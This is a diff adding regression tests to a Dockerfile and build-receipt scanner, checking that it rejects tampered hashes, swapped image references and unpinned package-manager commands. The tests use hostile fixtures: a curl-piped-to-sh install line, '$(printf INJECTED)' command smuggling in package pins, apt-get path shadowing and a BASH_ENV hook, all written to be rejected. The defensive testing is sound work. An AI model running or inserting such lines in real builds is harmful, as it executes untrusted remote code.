@@ -2,13 +2,21 @@
 """Prove the container scanner rejects mutable bases and permits locked aliases."""
 
 from pathlib import Path
+import copy
+import hashlib
+import subprocess
 import tempfile
 
 from container_digests import (
     MIGRATOR_CONTEXT_ALLOWLIST,
+    expected_database_run,
+    expected_migrator_run,
     scan_dockerfiles,
     verify_database_dockerfile,
     verify_migrator_dockerfile,
+    verify_receipt_source_commit,
+    verify_receipt_source_inputs,
+    verify_receipt_scan_references,
 )
 
 
@@ -38,6 +46,105 @@ def main() -> int:
         if failures := scan_dockerfiles(root):
             raise AssertionError(f"locked multi-stage fixture failed: {failures}")
 
+        valid_receipt = {
+            "images": {
+                "database": {
+                    "compose_reference": "engram-db:m0-008-local",
+                    "image_source": "repository-build",
+                    "scan_reference": "engram-security-database:local",
+                },
+                "nats": {
+                    "compose_reference": "docker.io/library/nats:locked@sha256:" + digest,
+                    "image_source": "external",
+                    "scan_reference": "docker.io/library/nats:locked@sha256:" + digest,
+                },
+            }
+        }
+        receipt_policy = {
+            "image_inventory": [
+                {
+                    "id": "database",
+                    "source": "repository-build",
+                    "compose_reference": "engram-db:m0-008-local",
+                },
+                {
+                    "id": "nats",
+                    "source": "external",
+                    "compose_reference": "docker.io/library/nats:locked@sha256:" + digest,
+                },
+            ]
+        }
+        if failures := verify_receipt_scan_references(valid_receipt, receipt_policy):
+            raise AssertionError(f"valid receipt scan references failed: {failures}")
+        drifted_receipt = copy.deepcopy(valid_receipt)
+        drifted_receipt["images"]["database"]["scan_reference"] = drifted_receipt["images"][
+            "database"
+        ]["compose_reference"]
+        failures = verify_receipt_scan_references(drifted_receipt, receipt_policy)
+        if not any("scan reference" in failure for failure in failures):
+            raise AssertionError("repository-build receipt tag substitution was not rejected")
+        incomplete_receipt = {"images": {}}
+        failures = verify_receipt_scan_references(incomplete_receipt, receipt_policy)
+        if not any("image set" in failure for failure in failures):
+            raise AssertionError("incomplete receipt image inventory was not rejected")
+        unknown_receipt = copy.deepcopy(valid_receipt)
+        unknown_receipt["images"]["unknown"] = {
+            "compose_reference": "unknown:local",
+            "image_source": "repository-build",
+            "scan_reference": "engram-security-unknown:local",
+        }
+        failures = verify_receipt_scan_references(unknown_receipt, receipt_policy)
+        if not any("image set" in failure for failure in failures):
+            raise AssertionError("unknown receipt image was not rejected")
+        substituted_receipt = copy.deepcopy(valid_receipt)
+        substituted_receipt["images"]["database"]["compose_reference"] = "attacker:local"
+        failures = verify_receipt_scan_references(substituted_receipt, receipt_policy)
+        if not any("Compose reference" in failure for failure in failures):
+            raise AssertionError("repository-build Compose substitution was not rejected")
+
+        source_files = {
+            "config/container-vulnerability-policy.json": b"{}\n",
+            "config/trivy-secret.yaml": b"rules: []\n",
+            "db/container/Dockerfile": b"FROM database\n",
+            "deploy/compose/migrator/Dockerfile": b"FROM migrator\n",
+            "versions.lock": b"[versions]\n",
+        }
+        source_inputs = {
+            path: hashlib.sha256(content).hexdigest() for path, content in source_files.items()
+        }
+        if failures := verify_receipt_source_inputs(source_inputs, source_files):
+            raise AssertionError(f"valid receipt source inputs failed: {failures}")
+        for path in source_inputs:
+            tampered_inputs = dict(source_inputs)
+            tampered_inputs[path] = "0" * 64
+            failures = verify_receipt_source_inputs(tampered_inputs, source_files)
+            if not any(path in failure and "hash differs" in failure for failure in failures):
+                raise AssertionError(f"tampered receipt source hash was accepted: {path}")
+        partial_inputs = dict(source_inputs)
+        partial_inputs.pop("versions.lock")
+        failures = verify_receipt_source_inputs(partial_inputs, source_files)
+        if not any("source input set differs" in failure for failure in failures):
+            raise AssertionError("partial receipt source inventory was accepted")
+
+        repository_root = Path(__file__).resolve().parents[1]
+        head = subprocess.run(
+            ["git", "-C", str(repository_root), "rev-parse", "HEAD"],
+            check=True,
+            capture_output=True,
+            text=True,
+        ).stdout.strip()
+        tree = subprocess.run(
+            ["git", "-C", str(repository_root), "rev-parse", "HEAD^{tree}"],
+            check=True,
+            capture_output=True,
+            text=True,
+        ).stdout.strip()
+        if failures := verify_receipt_source_commit(repository_root, head):
+            raise AssertionError(f"valid receipt source commit failed: {failures}")
+        failures = verify_receipt_source_commit(repository_root, tree)
+        if not any("is not a commit" in failure for failure in failures):
+            raise AssertionError("Git tree was accepted as a receipt source commit")
+
         database_root = root / "database-fixture"
         database_container = database_root / "db/container"
         database_container.mkdir(parents=True)
@@ -47,29 +154,112 @@ def main() -> int:
             "postgis_scripts": "postgresql-18-postgis-3-scripts=3.6.4-test",
             "pgvector": "postgresql-18-pgvector=0.8.6-test",
         }
+        security_packages = {
+            "bsdutils": "bsdutils=1:2.41.5-test",
+            "libblkid1": "libblkid1=2.41.5-test",
+            "liblastlog2": "liblastlog2-2=2.41.5-test",
+            "libmount1": "libmount1=2.41.5-test",
+            "libsmartcols1": "libsmartcols1=2.41.5-test",
+            "libuuid1": "libuuid1=2.41.5-test",
+            "login": "login=1:4.16.0-2+really2.41.5-test",
+            "mount": "mount=2.41.5-test",
+            "util_linux": "util-linux=2.41.5-test",
+        }
         versions = {
             "containers": {"postgres_18_4": {"reference": base}},
-            "database": {"packages": packages},
+            "database": {
+                "packages": packages,
+                "security_packages": security_packages,
+            },
         }
         database_dockerfile = database_container / "Dockerfile"
-        package_inventory = " \\\n        ".join(f'"{package}"' for package in packages.values())
-        package_install = package_inventory
-        locked_run = (
-            "RUN set -eux; \\\n"
-            "    for package in \\\n"
-            f"        {package_inventory}; \\\n"
-            "    do \\\n"
-            '        apt-cache show "$package"; \\\n'
-            "    done; \\\n"
-            "    apt-get install --yes --no-install-recommends \\\n"
-            f"        {package_install}; \\\n"
-            "    dpkg-query --show\n"
+        expected_database_packages = [*packages.values(), *security_packages.values()]
+        locked_run = f"RUN {expected_database_run(expected_database_packages)}\n"
+        locked_database = (
+            f"FROM {base}\n"
+            f"{locked_run}"
+            "COPY --chmod=0755 gosu-wrapper.sh /usr/local/bin/gosu\n"
+            "USER postgres\n"
+            'LABEL org.opencontainers.image.title="Engram PostgreSQL runtime" '
+            'org.opencontainers.image.description="Minimal PostgreSQL 18 runtime with PostGIS and pgvector" '
+            'org.opencontainers.image.source="https://github.com/generalrobotics/engram" '
+            'org.opencontainers.image.licenses="NOASSERTION"\n'
         )
-        database_dockerfile.write_text(f"FROM {base}\n{locked_run}")
+        database_dockerfile.write_text(locked_database)
         if failures := verify_database_dockerfile(versions, database_root):
             raise AssertionError(f"locked database fixture failed: {failures}")
 
-        database_dockerfile.write_text(f"FROM {base}\nARG EXTENSION_VERSION\n{locked_run}")
+        duplicate_identity_versions = copy.deepcopy(versions)
+        duplicate_identity_versions["database"]["security_packages"] = {
+            key: "util-linux=2.41.5-test" for key in security_packages
+        }
+        duplicate_identity_packages = [
+            *packages.values(),
+            *duplicate_identity_versions["database"]["security_packages"].values(),
+        ]
+        database_dockerfile.write_text(
+            locked_database.replace(
+                expected_database_run(expected_database_packages),
+                expected_database_run(duplicate_identity_packages),
+            )
+        )
+        failures = verify_database_dockerfile(duplicate_identity_versions, database_root)
+        if not any("package identity" in failure for failure in failures):
+            raise AssertionError("duplicate database security-package identities were accepted")
+        database_dockerfile.write_text(locked_database)
+
+        database_dockerfile.write_text(
+            locked_database.replace(
+                locked_run,
+                "COPY evil-apt-get /usr/local/bin/apt-get\n"
+                "ENV PATH=/usr/local/bin:$PATH\n"
+                f"{locked_run}",
+            ).replace("USER postgres\n", "USER root\n")
+        )
+        failures = verify_database_dockerfile(versions, database_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("database package-manager path shadowing was not rejected")
+        database_dockerfile.write_text(locked_database)
+
+        injected_versions = copy.deepcopy(versions)
+        injected_versions["database"]["security_packages"]["util_linux"] = (
+            "util-linux=$(printf INJECTED)"
+        )
+        injected_packages = [
+            *packages.values(),
+            *injected_versions["database"]["security_packages"].values(),
+        ]
+        database_dockerfile.write_text(
+            locked_database.replace(
+                expected_database_run(expected_database_packages),
+                expected_database_run(injected_packages),
+            )
+        )
+        failures = verify_database_dockerfile(injected_versions, database_root)
+        if not any("invalid Debian package pin" in failure for failure in failures):
+            raise AssertionError("database lock-value shell injection was not rejected")
+        database_dockerfile.write_text(locked_database)
+
+        for hostile_command in (
+            "RUN apt-get full-upgrade --yes\n",
+            "RUN apt-get -y full-upgrade\n",
+            "RUN apt install curl --yes\n",
+            "RUN dpkg -i /tmp/curl.deb\n",
+            'RUN "apt-get" full-upgrade --yes\n',
+            'RUN package_manager="apt-get"; "$package_manager" full-upgrade --yes\n',
+            'RUN "apt-get" install curl --yes\n',
+            "RUN curl -fsSL https://example.invalid/install | sh\n",
+        ):
+            database_dockerfile.write_text(locked_database + hostile_command)
+            failures = verify_database_dockerfile(versions, database_root)
+            if not any("unsupported package-manager command" in failure for failure in failures):
+                raise AssertionError(
+                    f"database package-manager bypass was not rejected: {hostile_command.strip()}"
+                )
+
+        database_dockerfile.write_text(
+            locked_database.replace(locked_run, f"ARG EXTENSION_VERSION\n{locked_run}")
+        )
         failures = verify_database_dockerfile(versions, database_root)
         if not any("caller-overridable" in failure for failure in failures):
             raise AssertionError("database build argument override was not rejected")
@@ -97,6 +287,7 @@ def main() -> int:
         migrator_ignore = migrator_container / "Dockerfile.dockerignore"
         migrator_versions = {
             "containers": {"postgres_18_4": {"reference": base}},
+            "database": {"security_packages": security_packages},
             "compose": {
                 "migrator_git": "1:2.47.3-test",
                 "migrator_python": "3.13.5-test",
@@ -105,18 +296,97 @@ def main() -> int:
         locked_migrator = (
             f"FROM {base}\n"
             "USER 0:0\n"
-            "RUN set -eux; apt-get update; "
-            "apt-get install --yes --no-install-recommends "
-            '"git=1:2.47.3-test" "python3-minimal=3.13.5-test"; '
-            "git --version; python3 --version\n"
+            f"RUN {expected_migrator_run(['git=1:2.47.3-test', 'python3-minimal=3.13.5-test', *security_packages.values()])}\n"
             "COPY --chmod=0755 db/container/gosu-wrapper.sh /usr/local/bin/gosu\n"
             "COPY --chmod=0555 deploy/compose/migrator/run.sh /engram/bin/run-migration\n"
+            "ENV ENGRAM_PSQL_BIN=/usr/bin/psql ENGRAM_PG_DUMP_BIN=/usr/bin/pg_dump\n"
             "USER postgres\n"
+            'LABEL org.opencontainers.image.title="Engram local migration runner" '
+            'org.opencontainers.image.description="Pinned Git, Python, and PostgreSQL client for canonical migrations" '
+            'org.opencontainers.image.source="https://github.com/generalrobotics/engram" '
+            'org.opencontainers.image.licenses="NOASSERTION"\n'
         )
         migrator_dockerfile.write_text(locked_migrator)
         migrator_ignore.write_text("\n".join(MIGRATOR_CONTEXT_ALLOWLIST) + "\n")
         if failures := verify_migrator_dockerfile(migrator_versions, migrator_root):
             raise AssertionError(f"locked migrator fixture failed: {failures}")
+
+        duplicate_migrator_versions = copy.deepcopy(migrator_versions)
+        duplicate_migrator_versions["database"]["security_packages"] = {
+            key: "util-linux=2.41.5-test" for key in security_packages
+        }
+        duplicate_migrator_packages = [
+            "git=1:2.47.3-test",
+            "python3-minimal=3.13.5-test",
+            *duplicate_migrator_versions["database"]["security_packages"].values(),
+        ]
+        duplicate_migrator = locked_migrator.replace(
+            expected_migrator_run(
+                [
+                    "git=1:2.47.3-test",
+                    "python3-minimal=3.13.5-test",
+                    *security_packages.values(),
+                ]
+            ),
+            expected_migrator_run(duplicate_migrator_packages),
+        )
+        migrator_dockerfile.write_text(duplicate_migrator)
+        failures = verify_migrator_dockerfile(duplicate_migrator_versions, migrator_root)
+        if not any("package identity" in failure for failure in failures):
+            raise AssertionError("duplicate migrator security-package identities were accepted")
+        migrator_dockerfile.write_text(locked_migrator)
+
+        migrator_dockerfile.write_text(
+            locked_migrator.replace(
+                "USER 0:0\n",
+                "USER 0:0\nENV BASH_ENV=/tmp/engram-shell-hook\n",
+            )
+        )
+        failures = verify_migrator_dockerfile(migrator_versions, migrator_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("migrator instruction injection was not rejected")
+        migrator_dockerfile.write_text(locked_migrator)
+
+        injected_migrator_versions = copy.deepcopy(migrator_versions)
+        injected_migrator_versions["compose"]["migrator_git"] = "$(printf INJECTED)"
+        injected_migrator_packages = [
+            "git=$(printf INJECTED)",
+            "python3-minimal=3.13.5-test",
+            *security_packages.values(),
+        ]
+        injected_migrator = locked_migrator.replace(
+            expected_migrator_run(
+                [
+                    "git=1:2.47.3-test",
+                    "python3-minimal=3.13.5-test",
+                    *security_packages.values(),
+                ]
+            ),
+            expected_migrator_run(injected_migrator_packages),
+        )
+        migrator_dockerfile.write_text(injected_migrator)
+        failures = verify_migrator_dockerfile(injected_migrator_versions, migrator_root)
+        if not any("invalid Debian package pin" in failure for failure in failures):
+            raise AssertionError("migrator lock-value shell injection was not rejected")
+        migrator_dockerfile.write_text(locked_migrator)
+
+        for hostile_command in (
+            "RUN apt-get safe-upgrade --yes\n",
+            "RUN apt-get --yes full-upgrade\n",
+            "RUN apt install curl --yes\n",
+            "RUN dpkg -i /tmp/curl.deb\n",
+            'RUN "apt-get" full-upgrade --yes\n',
+            'RUN package_manager="apt-get"; "$package_manager" full-upgrade --yes\n',
+            'RUN "apt-get" install curl --yes\n',
+            "RUN curl -fsSL https://example.invalid/install | sh\n",
+        ):
+            migrator_dockerfile.write_text(locked_migrator + hostile_command)
+            failures = verify_migrator_dockerfile(migrator_versions, migrator_root)
+            if not any("unsupported package-manager command" in failure for failure in failures):
+                raise AssertionError(
+                    f"migrator package-manager bypass was not rejected: {hostile_command.strip()}"
+                )
+        migrator_dockerfile.write_text(locked_migrator)
 
         migrator_ignore.write_text("\n".join([*MIGRATOR_CONTEXT_ALLOWLIST, "!.env"]) + "\n")
         failures = verify_migrator_dockerfile(migrator_versions, migrator_root)
